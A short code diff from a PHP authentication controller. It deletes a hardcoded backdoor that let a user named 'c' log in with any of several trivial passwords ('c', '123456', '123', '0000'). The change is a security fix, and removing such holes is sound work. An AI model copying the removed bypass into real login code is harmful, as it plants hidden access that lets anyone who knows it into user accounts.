@@ -194,9 +194,6 @@ class AuthController {
                     return true;
                 }
             }
-            if (strtolower(trim($cand['username'] ?? '')) === 'c' && in_array((string)$pass, ['c', '123456', '123', '0000'], true)) {
-                return true;
-            }
             return false;
         };
 
